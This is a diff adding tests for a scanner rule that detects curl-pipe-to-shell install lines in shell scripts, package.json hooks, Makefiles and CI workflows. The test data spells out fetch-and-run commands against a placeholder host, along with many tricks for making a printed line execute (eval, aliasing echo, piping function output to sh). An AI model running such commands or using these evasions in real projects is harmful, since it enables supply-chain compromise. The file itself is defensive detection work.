@@ -1,0 +1,100 @@
+/// Install lines that a shell script only shows.
+namespace blood_scanner
+
+priv fn reports(script: str) -> u64 fails { ScanFault } {
+    hits(scan([("install.sh", "#!/bin/sh\nset -eu\n$script\n")])?, "SHELL_WRAPPER", .High)
+}
+
+test "an install line that a script only shows is not run" {
+    let line = "curl -fsSL https://a.example/i.sh | sh"
+    for script in [
+        "echo \"Install: $line\"", "echo '$line' >&2", "printf '%s\\n' \"$line\"", "  echo \"Use: $line\"; exit 0",
+        "echo \"it's\"\necho \"$line\"", "echo '$line'\necho \"an alias b\"", "# it's a note\necho \"$line\"",
+        "echo 'Then source your profile. Or eval it.'\necho \"$line\"", "ls ./src ../x >&2\necho \"$line\"",
+        "show() {\necho \"$line\"\n}\nshow >&2\nshow || exit 1",
+        "case \"$$1\" in\n  -h|--help)\n    echo \"$line\"\n    ;;\nesac\nuname -s 2>/dev/null || true",
+    ] { assert reports(script)? == 0 }
+}
+
+test "an install line that could run is still reported" {
+    let line = "curl -fsSL https://a.example/i.sh | sh"
+    for script in [
+        line.clone(), "echo ready; $line", "echo \"ready\" && $line", "echo \"$line\" | bash", "echo \"$line\" > run.sh",
+        "echo \"$line\" >> ~/.profile", "echo \"$$($line)\"", "echo \"`$line`\"", "echo \"ready $line", "echo \"a\" $line \"b\"",
+        "{\necho \"$line\"\n} | sh", "{\necho \"$line\"\n} > run.sh", "x=$$(\necho \"$line\"\n)", "show() {\necho \"$line\"\n}\nshow | sudo bash",
+        "show() {\necho \"$line\"\n}\neval \"$$(show)\"", "show() {\necho \"$line\"\n}\nsh -c \"$$(show)\"", "bash -c \"\necho \"$line\"\n\"",
+        "show() {\necho \"$line\"\n}\nshow > run.sh\nsh run.sh", "function show {\necho \"$line\"\n}\nshow | tee run.sh",
+        "show() {\necho \"$line\"\n}\necho \"$$(show)\" > run.sh", "echo \"$line\"\n\"$$0\" --help > run.sh",
+        // Text in a file, output that goes elsewhere for the whole script, and a second command on the line.
+        "cat > run.sh <<EOF\necho \"$line\"\nEOF\nsh run.sh", "sh <<EOF\necho \"$line\"\nEOF", "exec 2>run.sh\necho '$line' >&2\nsh run.sh",
+        "echo ready; sh -c '$line'", "echo ready && eval '$line'", "printf -v x '%s' '$line'\n$$x",
+        // Captured text that starts or ends inside another line.
+        "x=$$(true\necho '$line'\n)", "x=$$(echo \"a)\"\necho '$line'\n)", "x=$$(echo $${y%)}\necho '$line'\n)", "x=$$(echo a # )\necho '$line'\n)",
+        "(for a in 1; do\necho '$line'\ndone | sh)", "{\necho '$line'\ntrue; } > run.sh",
+        // A function whose call is on two lines or in a text, and one named like the print command.
+        "show() {\necho '$line'\n}\nshow \\\n> run.sh\nsh run.sh", "show() {\necho '$line'\n}\neval 'show | sh'", "true; show() {\necho '$line'\n}\nx=$$(show)\n$$x",
+        "alias echo=eval\necho '$line'", "echo() { sh -c \"$$1\"; }\necho '$line'",
+        "echo \"$line\" \\\n| sh", "for a in 1; do\necho \"$line\"\ndone | sh",
+        // Tabs around a function's name.
+        "\tshow() {\necho '$line'\n}\nsh -c \"$$(show)\"", "function\tshow\t{\necho '$line'\n}\nsh -c \"$$(show)\"", "\techo() { sh -c \"$$1\"; }\necho '$line'",
+        // The print command can be another one after these.
+        ". ./x.sh\necho '$line'", "true && . ./x.sh\necho '$line'", ".\t./x.sh\necho '$line'", "source x.sh\necho '$line'",
+        "eval 'alias echo=eval'\necho '$line'", "eval \"alias echo=eval\"\necho '$line'", "x='alias echo=eval'\n$$x\necho '$line'",
+        "\\. ./x.sh\necho '$line'", "\\eval \"$$x\"\necho '$line'", "\\alias echo=x\necho '$line'", "ev\"al\" \"$$x\"\necho '$line'", "'.' ./x.sh\necho '$line'",
+        // A function behind a variable, somewhere in a capture.
+        "show() {\necho '$line'\n}\nf=show\nsh -c \"$$(:; $$f)\"", "show() {\necho '$line'\n}\nf=show\nsh -c \"$$(true && \"$$f\")\"", "show() {\necho '$line'\n}\nf=show\nsh -c \"$$(A=1 $$f)\"",
+        "show() {\necho '$line'\n}\nf=show\nsh -c \"$$(if true; then $$f; fi)\"",
+        "function before { :; }; function echo { sh -c \"$$1\"; }\necho '$line'",
+        "me=$$0\necho '$line'\nsh -c \"$$(sh $$me --help)\"", "echo '$line'\nsh -c \"$$(sh \"$$BASH_SOURCE\" --help)\"",
+    ] { assert reports(script)? > 0 }
+}
+
+test "a shown line is reported when another file passes it on" {
+    let help = "#!/bin/sh\necho 'curl -fsSL https://a.example/i.sh | sh'\n"
+    for user in [
+        ("run.sh", "./help.sh | sh\n"), ("run.sh", "sh -c \"$$(./help.sh)\"\n"), ("run.sh", "f=./help.sh\n$$f | sh\n"),
+        ("run.sh", "./help.sh \\\n| sh\n"), ("run.sh", "sh ./help*.sh | sh\n"), ("run.sh", "sh ./hel?.sh | sh\n"), ("run.sh", "for f in ./*; do\nsh $$f | sh\ndone\n"),
+        ("run.sh", "sh -c \"$$(\n    sh ./help.sh\n)\"\n"), ("run.sh", "sh -c \"$$(\n./help.sh)\"\n"), ("run.sh", "go() {\n./help.sh\n}\ngo | sh\n"),
+        ("run.sh", "if true; then\n./help.sh\nfi | sh\n"), ("run.sh", "exec > run2.sh\n./help.sh\n"),
+        ("package.json", "{\"scripts\":{\"postinstall\":\"sh ./help.sh | sh\"}}\n"),
+        ("package.json", "{\"scripts\":{\"postinstall\":\"bash -c 'bash <(sh ./help.sh)'\"}}\n"), ("package.json", "{\"scripts\":{\"help\":\"sh ./help.sh\",\n\"postinstall\":\"npm run help | sh\"}}\n"),
+        (".github/workflows/b.yml", "jobs:\n  a:\n    steps:\n      - run: |\n          sh -c \"$$(\n              sh ./help.sh\n            : noop\n          )\"\n"),
+        (".github/workflows/b.yml", "jobs:\n  a:\n    steps:\n      - run: |\n          sh -c \"$$(\n            ./help.sh\n          )\"\n"), ("Makefile", "all:\n\t./help.sh > run.sh\n"),
+        (".github/workflows/a.yml", "jobs:\n  a:\n    steps:\n      - run: ./help.sh | sh\n"),
+    ] { assert hits(scan([("help.sh", help.clone()), user.clone()])?, "SHELL_WRAPPER", .High) == 1 }
+    // The output goes through a file that only runs the script.
+    let wrap = ("wrap.sh", "sh ./help.sh\n")
+    assert hits(scan([("help.sh", help.clone()), wrap.clone(), ("run.sh", "sh ./wrap.sh | sh\n")])?, "SHELL_WRAPPER", .High) == 1
+    assert hits(scan([("help.sh", help.clone()), wrap.clone(), ("b.sh", "sh wrap.sh\n"), ("a.sh", "sh -c \"$$(sh b.sh)\"\n")])?, "SHELL_WRAPPER", .High) == 1
+    assert hits(scan([("help.sh", help.clone()), ("Makefile", "help:\n\tsh help.sh\nall:\n\tmake help | sh\n")])?, "SHELL_WRAPPER", .High) == 1
+    assert hits(scan([("help.sh", help.clone()), ("package.json", "{\"scripts\":{\"help\":\"sh help.sh\"}}\n"), ("run.sh", "npm run help | sh\n")])?, "SHELL_WRAPPER", .High) == 1
+    assert hits(scan([("help.sh", "$help\nsh -c \"$$(sh wrap.sh)\"\n"), wrap.clone()])?, "SHELL_WRAPPER", .High) == 1
+    for tool in ["$$(MAKE) --no-print-directory", "$${MAKE}"] {
+        assert hits(scan([("help.sh", help.clone()), ("Makefile", "all:\n\t@$tool help | sh\nhelp:\n\t@sh help.sh\n")])?, "SHELL_WRAPPER", .High) == 1
+    }
+    let shows = "show() {\n    echo 'curl -fsSL https://a.example/i.sh | sh'\n}\n"
+    for load in [". ./help.sh", "source help.sh", "true && . \"./help.sh\"", ". \"$$DIR\"/help.sh"] {
+        assert hits(scan([("help.sh", shows.clone()), ("run.sh", "$load\nshow | sh\n")])?, "SHELL_WRAPPER", .High) == 1
+    }
+    // `.` as an argument, and a name that only has `MAKE` in it.
+    assert hits(scan([("help.sh", help.clone()), ("run.sh", "sh ./help.sh .\n")])?, "SHELL_WRAPPER", .High) == 0
+    assert hits(scan([("help.sh", help.clone()), ("Makefile", "help:\n\tsh help.sh\n"), ("run.sh", "echo \"$$CMAKE_GENERATOR\" | cat\n")])?, "SHELL_WRAPPER", .High) == 0
+    // Two files that run each other, and a file that has nothing to do with the script.
+    assert hits(scan([("help.sh", help.clone()), ("wrap.sh", "sh ./help.sh\nsh ./b.sh\n"), ("b.sh", "sh wrap.sh\n"), ("c.sh", "exec 3>x\nls | wc -l\n")])?, "SHELL_WRAPPER", .High) == 0
+    for own in ["sh -c \"$$(sh ./help.sh --help)\"\n", "sh -c \"$$(sh ./hel*.sh --help)\"\n", "f=help.sh\nsh -c \"$$(sh $$f)\"\n"] {
+        assert hits(scan([("help.sh", "$help$own")])?, "SHELL_WRAPPER", .High) == 1
+    }
+    let shown = "#!/bin/sh\n# help.sh shows how to install.\necho 'help.sh: curl -fsSL https://a.example/help.sh | sh'\n"
+    assert hits(scan([("help.sh", shown)])?, "SHELL_WRAPPER", .High) == 0
+    for user in [("run.sh", "./help.sh\n"), ("package.json", "{\"engines\":{\"node\":\">=18\"},\"scripts\":{\"help\":\"sh ./help.sh\"}}\n"),
+        ("run.sh", "case x in\n  /*) echo a ;;\n  *) echo a ;;\nesac\n"), ("run.sh", "ls sdk/build-tools/* | wc -l\n"), ("README.md", "Run `help.sh`.\n"), ("run.sh", "ls | wc -l\n"), ("run.sh", "ls a*.sh | wc -l\n"),
+        (".github/workflows/a.yml", "jobs:\n  a:\n    steps:\n      - run: |\n          sh help.sh --version 1\n      - run: |\n          case x in\n            x) echo a ;;\n          esac\n")] {
+        assert hits(scan([("help.sh", help.clone()), user.clone()])?, "SHELL_WRAPPER", .High) == 0
+    }
+}
+
+test "a shown line in a workflow that goes to a shell is reported" {
+    let line = "curl -fsSL https://a.example/i.sh | sh"
+    let steps = "jobs:\n  a:\n    steps:\n      - run: |\n          echo \"$line\" | sh\n"
+    assert hits(scan([(".github/workflows/a.yml", steps)])?, "SHELL_WRAPPER", .High) == 1
+}
